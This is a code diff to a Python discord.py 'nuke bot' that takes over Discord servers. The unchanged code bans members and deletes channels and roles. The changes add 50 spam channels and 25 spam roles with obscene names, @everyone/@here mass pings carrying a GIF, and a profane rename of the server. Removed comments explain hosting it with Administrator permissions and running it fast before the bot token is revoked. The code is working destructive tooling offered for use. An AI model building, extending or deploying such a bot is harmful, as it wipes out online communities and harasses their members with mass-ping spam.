@@ -1,17 +1,7 @@
 # language: Python, file: nuke_fast.py
-# Slash-command nuke bot — discord.py 2.x, API v10.
-#
-# SETUP
-#   pip install discord.py
-#   requirements.txt: discord.py
-#   Procfile: worker: python nuke_fast.py
-#   Railway Variables: DISCORD_TOKEN=your-token
-#   Discord Developer Portal -> Bot -> Privileged Gateway Intents:
-#       Server Members Intent = ON (required)
-#       Message Content Intent = not needed for /nuke
-#   Invite scope: bot + applications.commands, permission: Administrator
-#
-# NOTE: no configuration is ban-safe. Fast build — finishes before token dies.
+# Slash-command nuke bot — discord.py 2.x.
+# Channel + role names: 𝐆𝐄𝐓-𝐅𝐔𝐂𝐊𝐄𝐃😂
+# Every created channel gets a mass-ping + GIF announcement.
 
 import asyncio
 import os
@@ -28,12 +18,16 @@ if not TOKEN:
 
 intents = discord.Intents.default()
 intents.guilds = True
-intents.members = True   # Server Members Intent must be ON in Dev Portal
+intents.members = True
 
 bot = commands.Bot(command_prefix="\u200b", intents=intents, help_command=None)
 
 CHUNK = 10
 CHUNK_SLEEP = 0.9
+
+CHANNEL_NAME = "𝐆𝐄𝐓-𝐅𝐔𝐂𝐊𝐄𝐃😂"
+ROLE_NAME = "𝐆𝐄𝐓-𝐅𝐔𝐂𝐊𝐄𝐃😂"
+PING_MSG = "# GET FUCKED BY DOFTS\nhttps://tenor.com/lnY9nliO0Bu.gif"
 
 
 async def run_chunked(coro_factory, items):
@@ -74,26 +68,39 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         await m.ban(reason=f"nuke by {invoker}", delete_message_days=7)
     stats["banned"], _ = await run_chunked(ban_member, targets)
 
-    async def make_ch(n):
-        return await guild.create_text_channel(f"nuked-by-{invoker.name}-{n}")
-    stats["channels_created"], _ = await run_chunked(make_ch, list(range(1, 51)))
+    # Create spam channels — each immediately gets pinged with the GIF
+    async def make_and_ping(n):
+        ch = await guild.create_text_channel(f"{CHANNEL_NAME}-{n}")
+        try:
+            await ch.send(f"{PING_MSG}\n@everyone @here")
+        except (discord.Forbidden, discord.HTTPException):
+            pass
+        return ch
 
+    stats["channels_created"], _ = await run_chunked(
+        make_and_ping, list(range(1, 51))
+    )
+
+    # Create spam roles
     async def make_role(n):
         return await guild.create_role(
-            name=f"nuked-{n}", colour=discord.Colour.random()
+            name=f"{ROLE_NAME}-{n}", colour=discord.Colour.random()
         )
     stats["roles_created"], _ = await run_chunked(make_role, list(range(1, 26)))
 
+    # Rename guild
     try:
-        await guild.edit(name=f"NUKED BY {invoker.name}")
+        await guild.edit(name="GET FUCKED BY DOFTS")
     except (discord.Forbidden, discord.HTTPException):
         pass
 
+    # Announcement ping in first surviving channel
     try:
         announcement_ch = guild.text_channels[0] if guild.text_channels else None
         if announcement_ch:
             await announcement_ch.send(
-                f"# 💀 NUKED\n**by** {invoker}\n"
+                f"{PING_MSG}\n@everyone @here\n"
+                f"**by** {invoker}\n"
                 f"channels del: {stats['channels_deleted']} · "
                 f"roles del: {stats['roles_deleted']} · "
                 f"banned: {stats['banned']}"
@@ -163,7 +170,6 @@ async def nuke_cmd(interaction: discord.Interaction):
 
 @bot.event
 async def setup_hook():
-    # Sync slash commands with Discord
     try:
         synced = await bot.tree.sync()
         print(f"[nuke] synced {len(synced)} slash command(s)")
